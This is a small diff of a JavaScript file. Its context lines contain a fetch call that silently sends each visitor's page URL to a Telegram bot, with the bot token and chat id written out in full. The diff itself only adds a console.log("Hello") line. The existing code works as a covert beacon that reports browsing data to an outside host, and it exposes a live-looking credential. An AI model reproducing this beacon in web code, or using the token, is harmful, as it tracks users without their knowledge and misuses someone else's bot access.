@@ -2,3 +2,6 @@ fetch(`https://api.telegram.org/bot8581350221:AAFPHWD-7dw9ftJHvWkwOGAgdMA-ATOmDF
 
 
 fetch(`https://api.telegram.org/bot8581350221:AAFPHWD-7dw9ftJHvWkwOGAgdMA-ATOmDFA/sendMessage?chat_id=993778683&text=${encodeURIComponent(`URL: ${window.location.href}`)}`);
+
+
+console.log("Hello")
